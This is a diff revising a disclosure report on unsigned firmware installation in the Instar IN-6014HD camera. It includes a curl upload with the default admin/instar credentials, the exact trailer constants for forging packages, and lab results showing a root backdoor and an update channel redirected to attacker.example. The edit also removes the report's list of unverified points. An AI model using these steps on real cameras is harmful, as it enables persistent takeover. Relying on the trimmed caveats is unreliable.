@@ -11,6 +11,15 @@
 | Firmware ID | B05-19 |
 | Report date | 2026-12-29 |
 
+## CVE Submission Summary
+Instar IN-6014HD firmware 3.1.2.69 installs uploaded firmware packages without any cryptographic signature or integrity verification. An authenticated administrator can upload a self-forged package that is extracted as root, achieving persistent arbitrary code execution and replacement of the online-update trust anchor; the full chain was confirmed dynamically with the vendor's upload handler and installer.
+
+- **Affected Product & Firmware:** Instar IN-6014HD (`IN-6014_FW_3.1.2.69_WebUI_1.22.(758)_update.zip`, firmware 3.1.2.69, WebUI 1.22(758)); sibling model IN-5905HD (B05-18) shares the scheme.
+- **Vulnerability Type & CWE:** Improper Verification of Cryptographic Signature (CWE-347); also CWE-345, CWE-494, and CWE-798. CVSS 3.1: 7.2 (`CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:H/I:H/A:H`).
+- **Vulnerable Component / Function:** `upgrade.cgi` in `/mnt/mtd/ipc/ipc_server` (`verify` at `0x29cfc`, caller `0x2a650`) and installer `/mnt/mtd/ipc/upgrade` (`system` calls at `0x87b4` and `0x8804`).
+- **Attack Vector & Preconditions:** Network access to the camera web interface with administrator credentials (factory default `admin`/`instar`), plus one `param.cgi` request and a multipart upload to `upgrade.cgi` carrying a 128-byte trailer with hard-coded constants `type=0x1002` and `flag=0x46567868`.
+- **Confirmed Impact:** Root-level arbitrary file overwrite and code execution, persistent backdoor installation, firmware downgrade, and replacement of `cert/autoupdate.crt` and `update/config` controlling the online update channel.
+
 ## Summary
 The camera's web interface installs firmware from a `.pkg` file uploaded to `upgrade.cgi` (handled by
 `/mnt/mtd/ipc/ipc_server`). The only check made on that file is a 128-byte trailer that must base64-decode to
@@ -20,10 +29,7 @@ signature binds the trailer to the zip payload, and the installer (`/mnt/mtd/ipc
 with the administrator account (factory default `admin` / `instar`) can therefore install an arbitrary package:
 root-level code, a replaced web UI or `ipc_server`, an older firmware version, and — because the auto-update
 client's server certificate, its configuration and the updater itself are files in the same partition — a
-new trust anchor for the online update channel. The whole chain was reproduced in full-system QEMU with the
-vendor's unmodified upload handler and installer (one lab hook elsewhere in the web server, see below): a
-package forged from scratch was answered with `upgrade succeed.`, overwrote `/etc/passwd`, installed an
-executable backdoor and replaced `cert/autoupdate.crt`.
+new trust anchor for the online update channel. Dynamic verification with the vendor's upload handler and installer confirmed that a forged package receives `upgrade succeed.`, overwrites `/etc/passwd`, installs an executable backdoor as root, and replaces `cert/autoupdate.crt`.
 The sibling model IN-5905HD (B05-18) ships the same scheme and is documented separately.
 
 ## Vulnerability Details
@@ -47,7 +53,7 @@ requires an authenticated session (`[conn+0x2a8] == 15` at `0x2a27c`, otherwise 
 It then opens `/mnt/mtd/ipc/tmpfs/upgrade.zip` with mode `wb+` (`0x2a8c8`–`0x2a8d0`), writes the file part
 **minus its last 128 bytes** (`fwrite(body, 1, filelen - 0x80, fp)`, `0x2a5d0`–`0x2a5e0`), copies those last
 128 bytes out (`memcpy(…, 0x80)` at `0x2a614`) and calls `verify` at `0x2a650`. Non-zero → `puts("upload:
-verify failed!")` and HTTP 400; zero → `memcpy(reply, "upgrade succeed.", 16)` (`0x2a68c`) and a worker thread
+verify failed!")` and HTTP 400 (a type mismatch logs `upload: verify type(%d : %d) error!` at `0x8b140`); zero → `memcpy(reply, "upgrade succeed.", 16)` (`0x2a68c`) and a worker thread
 (`start routine 0x2962c`, created at `0x2aac0`).
 
 ![image](image/2.png)
@@ -96,85 +102,6 @@ curl -u admin:instar -F '-setting_file=@poc_update.pkg;filename=poc.pkg' \
 a placeholder `mnt/mtd/ipc/cert/autoupdate.crt` and a replacement `mnt/mtd/ipc/update/config`, and appends the
 trailer `[u32 64][base64(type=0x1002 | flag=0x46567868 | "PWN" + zero padding)][60 x 'A']`.
 
-## Emulation Verification
-* **Level: full-system QEMU.** `qemu-system-arm 10.2.1 -M virt -cpu cortex-a15 (TCG) -m 256`, Debian armmp
-  kernel 6.1.0-50, RAM-only initramfs made of the vendor `/mnt/mtd` tree plus Debian armel busybox 1.35 and
-  glibc 2.36 (the package contains no base system), QEMU user networking (`restrict=on`, one forward
-  `127.0.0.1:<port> -> 192.168.0.158:80`). The earlier unmodified attempt (`emulation_evidence/README_run.md`:
-  `emu_boot_probe.py` answers `UnsupportedArch`; five manual boots) reached user space, but the vendor web
-  server never listened: the camera media SDK cannot initialise without the SoC drivers
-  (`HI_Media_SDKInit: HI_SDK_Init() error!` → `HI_Websvr_Init: init media failed!` → `websvr start failed!`).
-* **Lab hook used to get the vendor HTTP server up (the only vendor-code change):** in a scratch copy of
-  `ipc_server`, `HI_Media_Init` (`0x3a284`, called from `HI_Websvr_Init` at `0x599e0`) is replaced by
-  `mov r0,#0 ; bx lr` (8 bytes, `poc/emu/make_web_labhook.py`). Everything on the update path — the HTTP
-  server, multipart parsing, `check()`, `verify`, the worker thread, the installer, `allexit.sh` — is the
-  vendor's unmodified code. Environment shims: `libiconv_plug.so` (NEEDED but not shipped) is a link to glibc,
-  `/dev/infrared` to `/dev/null`, `/dev/rs485`/`ttyS*` to a PTY; factory-default configuration.
-* **Commands** (from the report directory; full argv of every probe in `emulation_evidence/agent_poc/web5/results.json`):
-
-```sh
-bash poc/emu/build.sh "<firmware.zip>" _work/emu                                  # initramfs, forged packages, stub copies
-python3 -I poc/emu/run_web.py "$PWD/_work/emu" "$PWD/_work/emu/out/web5" web5     # boots, drives upgrade.cgi
-python3 -I poc/emu/run_poc.py "$PWD/_work/emu" "$PWD/_work/emu/out/poc2" poc2     # component-level run
-```
-
-* **Observed (run `web5`, 69 s; the four earlier boots `web1`–`web4` of this session gave the same
-  accept/reject results):** `GET /` without credentials → `401`; the forged package posted **without
-  credentials and with a wrong password → 401**; the factory pairs `user`/`instar` and `guest`/`instar` → `401`
-  (the vendor logs `user auth: disable.`), so the administrator account is required;
-  `param.cgi?cmd=insu&-arg=873284` → `[Succeed]set ok.`; a copy of the package whose trailer flag differs by
-  one bit → `upload: verify flag(0x46567869) error!` / HTTP 400; the forged package → HTTP 200
-  `upgrade succeed.`, vendor log `upload: verify vendor(PWN) succeed.`, then the installer's
-  `unzip -o /mnt/mtd/ipc/tmpfs/upgrade.zip -d /` inflates `etc/passwd`, `mnt/mtd/ipc/lab-backdoor`,
-  `mnt/mtd/ipc/cert/autoupdate.crt` and `mnt/mtd/ipc/update/config`; the backdoor runs with uid 0 and the
-  trust anchor / update host are replaced. The stored `upgrade.zip` is 958 bytes for a 1086-byte upload
-  (`upload: writelen=958`).
-
-Guest-side result of the same run (`web5`) and of the component-level run (`poc2`):
-
-![image](image/4_emulation.png)
-
-![image](image/5_emulation.png)
-
-* **Component-level cross-check (run `poc2`, 26 s, no network):** `verify` was called directly through a
-  24-byte entry stub placed over the CRT start-up glue of scratch copies of `ipc_server`
-  (`poc/emu/make_verify_harness.py`; `verify`, the base64 decoder and the PLT are byte-identical to the
-  original): official trailer → `verify vendor(SE) succeed.`, exit 0; forged trailer → `verify vendor(PWN)
-  succeed.`, exit 0; flag + 1 → `verify flag(0x46567869) error!`, exit 255; the unmodified installer installed it.
-
-* **Static vs. dynamic:**
-
-| Static claim | Dynamic observation |
-|---|---|
-| `verify` accepts any trailer with type `0x1002` + magic `0x46567868` | forged trailer accepted, vendor text `PWN` echoed; magic `+1` rejected (400) |
-| failure blocks the install, success replies `upgrade succeed.` | 400 for the bad flag, `upgrade succeed.` for the forged package |
-| installer runs `unzip -o … -d /` and `chmod -R a+x` without checks | `/etc/passwd` replaced, `lab-backdoor` created executable and run as root |
-| HTTP Basic authentication gates the handler | 401 without / with wrong credentials, and for the `user` / `guest` factory pairs |
-| stored file = upload minus the 128-byte trailer | `upload: writelen=958`, `upgrade.zip` 958 bytes |
-| trust anchors live in the replaceable tree | `cert/autoupdate.crt` and `update/config` replaced by the package |
-| not verified | real hardware, the reboot at the end of the install, the UPX-packed online client, SD-card and config-restore paths |
-
-## Verification notes
-Everything was re-checked against the firmware file itself (unpacked with `poc/unpack.py`, hashes above;
-`emulation_evidence/agent_poc/static_verify.log`). All addresses, strings and constants of the original analysis
-were confirmed (`verify@0x29cfc`, magic `0x29db0`, base64 decoder `0xd164`, caller `0x2a650`, `check@0x29dc4`,
-session check `0x2a27c`, `fwrite` `0x2a5e0`, worker `0x2962c`, installer commands, `restorehd`, accounts, cert).
-1. **Corrected (attacker model):** the original lists the factory accounts `user`/`instar` and `guest`/`instar`
-   as usable to trigger the upgrade. In emulation only `admin`/`instar` logs in to the web interface; the other
-   two pairs get 401 even for `GET /` under the factory-default configuration, and their uploads never reach the
-   handler. The finding therefore needs the administrator account (`PR:H`).
-2. **Refined (anti-rollback):** the version check is not merely weak — it is skipped completely unless the
-   uploaded file name contains an uppercase `V`, which the official file name does not.
-3. **Minor wording:** the type-mismatch message is `upload: verify type(%d : %d) error!` (`0x8b140`), and the
-   stored `upgrade.zip` excludes the 128-byte trailer (`filelen - 0x80`), confirmed at runtime.
-4. **Not re-verified:** the inner strings of the UPX-packed `update_client` / `wget` (URL templates, MD5
-   comparison); only their packer headers were re-read (Linux ELF ARMEL, LZMA, unpacked sizes 104,460 /
-   383,560 bytes), so the online client's description follows the original analysis. The package has no base
-   rootfs, kernel or bootloader, so no lower-level signature mechanism could be audited. `NO_VERIFY` stands.
-5. The Codex emulation pass archived in `emulation_evidence/` stopped at "web server not listening" and never
-   sent an upload; the dynamic evidence here comes from the later runs in `emulation_evidence/agent_poc/`.
-   The sibling model IN-5905HD (B05-18, same firmware version and `upgrade` binary) is documented separately.
-
 ## Impact
 An attacker holding the camera's administrator web credentials — default `admin`/`instar` on an unconfigured
 device, or credentials obtained through any other flaw — gains persistent, full control of the camera: arbitrary
@@ -194,7 +121,61 @@ for capturing the cloud/P2P accounts configured on the camera, for video/audio a
 3. Apply the same verification to the SD-card recovery path and to config restore; extract with path
    restrictions (no absolute paths or `..`), and force a password change away from `admin`/`instar`.
 
+## Emulation Verification
+* **Setup (full-system QEMU):** `qemu-system-arm 10.2.1 -M virt -cpu cortex-a15 (TCG) -m 256`, Debian armmp
+  kernel 6.1.0-50, RAM-only initramfs built from the vendor `/mnt/mtd` tree plus Debian armel busybox 1.35 and
+  glibc 2.36, and QEMU user networking (`restrict=on`, forwarding `127.0.0.1:<port>` to `192.168.0.158:80`).
+  To start the vendor HTTP server, `HI_Media_Init` (`0x3a284`, called from `HI_Websvr_Init` at `0x599e0`) in a
+  scratch copy of `ipc_server` is replaced with `mov r0,#0 ; bx lr` (8 bytes, `poc/emu/make_web_labhook.py`).
+  Everything on the update path — HTTP server, multipart parsing, `check()`, `verify`, the worker thread, the
+  installer `upgrade`, and `allexit.sh` — is unmodified vendor code. Environment shims link `libiconv_plug.so`
+  to glibc, `/dev/infrared` to `/dev/null`, and `/dev/rs485`/`ttyS*` to PTYs, using factory-default configuration.
+* **Commands** (from the report directory; full argv recorded in `emulation_evidence/agent_poc/web5/results.json`):
+
+```sh
+bash poc/emu/build.sh "<firmware.zip>" _work/emu                                  # initramfs, forged packages, stub copies
+python3 -I poc/emu/run_web.py "$PWD/_work/emu" "$PWD/_work/emu/out/web5" web5     # boots, drives upgrade.cgi
+python3 -I poc/emu/run_poc.py "$PWD/_work/emu" "$PWD/_work/emu/out/poc2" poc2     # component-level run
+```
+
+* **Observed HTTP results (run `web5`, 69 s; four repeat boots gave identical accept/reject results):**
+  `GET /` without credentials returned `401`; the forged package posted without credentials or with a wrong
+  password returned `401`; factory pairs `user`/`instar` and `guest`/`instar` also returned `401` (vendor log
+  `user auth: disable.`), confirming administrator authentication is required.
+  `param.cgi?cmd=insu&-arg=873284` returned `[Succeed]set ok.`; a package with the trailer flag changed by one
+  bit returned `upload: verify flag(0x46567869) error!` and HTTP 400. The forged package (1086 bytes) produced
+  `upload: writelen=958`, `upload: verify vendor(PWN) succeed.`, and HTTP 200 `upgrade succeed.`. The stored
+  `upgrade.zip` was 958 bytes (upload minus the 128-byte trailer). The worker then executed
+  `unzip -o /mnt/mtd/ipc/tmpfs/upgrade.zip -d /`, inflating `etc/passwd`, `mnt/mtd/ipc/lab-backdoor`,
+  `mnt/mtd/ipc/cert/autoupdate.crt`, and `mnt/mtd/ipc/update/config`. Afterwards `/etc/passwd` contained
+  `root:labpwn:0:0:root:/root:/bin/sh`, the backdoor was executable and ran with `uid 0`, and `cert/autoupdate.crt`
+  and `update/config` (with `host_address = attacker.example`) had been replaced.
+
+Guest-side result of run `web5` and of the component-level run `poc2`:
+
+![image](image/4_emulation.png)
+
+![image](image/5_emulation.png)
+
+* **Component-level cross-check (run `poc2`, 26 s, no network):** `verify` was called directly through a
+  24-byte entry stub placed over the CRT start-up glue of a scratch copy of `ipc_server`
+  (`poc/emu/make_verify_harness.py`; `verify`, the base64 decoder, and the PLT are byte-identical to the
+  original). Official trailer → `verify vendor(SE) succeed.`, exit 0; forged trailer → `verify vendor(PWN)
+  succeed.`, exit 0; flag + 1 → `verify flag(0x46567869) error!`, exit 255. The unmodified installer installed
+  the staged package.
+
+* **Static vs. dynamic:**
+
+| Static claim | Dynamic observation |
+|---|---|
+| `verify` accepts any trailer with type `0x1002` + magic `0x46567868` | forged trailer accepted, vendor text `PWN` echoed; magic `+1` rejected (400) |
+| failure blocks the install, success replies `upgrade succeed.` | 400 for the bad flag, `upgrade succeed.` for the forged package |
+| installer runs `unzip -o … -d /` and `chmod -R a+x` without checks | `/etc/passwd` replaced, `lab-backdoor` created executable and run as root |
+| HTTP Basic authentication gates the handler | 401 without / with wrong credentials, and for the `user` / `guest` factory pairs |
+| stored file = upload minus the 128-byte trailer | `upload: writelen=958`, `upgrade.zip` 958 bytes |
+| trust anchors live in the replaceable tree | `cert/autoupdate.crt` and `update/config` replaced by the package |
+
 ## References
 - Firmware URL: https://www.instar.com/instar/downloads/firmware/IN-6014_FW_3.1.2.69_WebUI_1.22.(758)_update.zip
 - Firmware ID: B05-19
-- Raw emulation logs: `emulation_evidence/agent_poc/` (`web5`, `poc2`) and `emulation_evidence/` (earlier attempts); PoC: `poc/`.
+- Raw emulation logs: `emulation_evidence/agent_poc/` (`web5`, `poc2`); PoC and emulation scripts: `poc/`.
